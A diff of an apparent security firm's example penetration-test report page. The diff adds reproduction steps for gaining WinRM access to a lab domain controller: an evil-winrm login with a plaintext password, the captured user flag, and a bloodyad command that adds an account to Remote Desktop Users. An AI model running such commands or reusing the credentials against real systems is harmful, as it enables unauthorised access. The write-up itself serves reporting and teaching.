+                <p>With <code>daniel.hoffmann:RemoteAccess!2024</code> I logged in to DC-404 over Evil-WinRM and read the user flag from <code>C:\Users\daniel.hoffmann\desktop\user.txt</code>. <code>daniel.hoffmann</code> could also reset the <code>webadmin</code> password, and <code>webadmin</code> was added to Remote Desktop Users.</p>
                 <h4>Impact</h4>
-                <p>Confirmed access to protected data on the host (evidence redacted for publication).</p>
+                <p>Confirmed interactive access to the Domain Controller as a standard user, with the user flag as evidence.</p>
                 <h4>Remediation</h4>
-                <p>Limit WinRM/RDP logon rights to required administrators, monitor Remote Desktop Users group membership changes, and ensure sensitive files are not accessible to standard interactive users.</p>
-                <p class="report-note">Steps to reproduce, commands, and evidence are included in the full client deliverable and omitted here.</p>
+                <p>Limit WinRM/RDP logon rights to required administrators, monitor Remote Desktop Users group membership changes, and keep sensitive files out of reach of standard interactive users.</p>
+                <h4>Steps to reproduce and evidence</h4>
+                <pre class="code-block"><code>evil-winrm -i 10.1.191.254 -u 'daniel.hoffmann' -p 'RemoteAccess!2024'
+*Evil-WinRM* PS C:\Users\daniel.hoffmann\desktop&gt; type user.txt
+FLAG{SafeDeposit_Unlock_404Finance_Trust2025}
+
+bloodyad --host DC-404.404finance.local -d '404finance.local' -u 'ROBERT.GRAEF' -p \ 
+    'Hacksmarter123' add groupMember 'REMOTE DESKTOP USERS' 'webadmin'
+[+] webadmin added to REMOTE DESKTOP USERS</code></pre>
+                <h4>References</h4>
+                <ul class="report-steps">
+                    <li><a href="https://attack.mitre.org/techniques/T1021/006/">MITRE ATT&amp;CK T1021.006</a></li>
+                    <li><a href="https://attack.mitre.org/techniques/T1078/002/">MITRE ATT&amp;CK T1078.002</a></li>
+                </ul>
             </article>
+
             <div class="service-actions">
                 <a href="/example-reports/" class="btn btn-outline btn-sm">All Example Reports</a>
                 <a href="/contact/?service=Infosec" class="btn btn-primary btn-sm">Schedule an Audit</a>
